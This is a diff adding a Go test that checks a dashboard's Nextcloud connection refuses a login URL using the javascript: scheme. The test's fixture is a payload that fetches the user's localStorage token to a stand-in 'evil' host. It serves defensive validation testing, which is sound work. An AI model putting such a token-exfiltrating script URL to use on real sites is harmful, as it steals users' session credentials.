@@ -158,3 +158,20 @@ func TestNextcloudThumbnailIsServedOnlyAsAnImage(t *testing.T) {
 	rec = a.admin(http.MethodGet, path, nil)
 	assert.Equal(t, http.StatusInternalServerError, rec.Code)
 }
+
+// A login page the dashboard would open as script is refused.
+func TestNextcloudLoginRefusesAJavascriptLoginURL(t *testing.T) {
+	a := newTestApp(t)
+	f := newFakeNextcloud(t)
+	f.loginURL = "javascript:fetch('//evil/'+localStorage.token)"
+	id := idOf(a.createConnection(map[string]any{
+		"source": model.SourceNextcloudMemories, "config": map[string]any{"url": f.srv.URL},
+	}))
+	path := fmt.Sprintf("/api/connections/%d/nextcloud/login", id)
+	rec := a.admin(http.MethodPost, path, nil)
+	assert.Equal(t, http.StatusBadRequest, rec.Code)
+	assert.NotContains(t, rec.Body.String(), "javascript:")
+	rec = a.admin(http.MethodGet, path, nil)
+	require.Equal(t, http.StatusOK, rec.Code)
+	assert.JSONEq(t, `{"state":"idle"}`, rec.Body.String())
+}
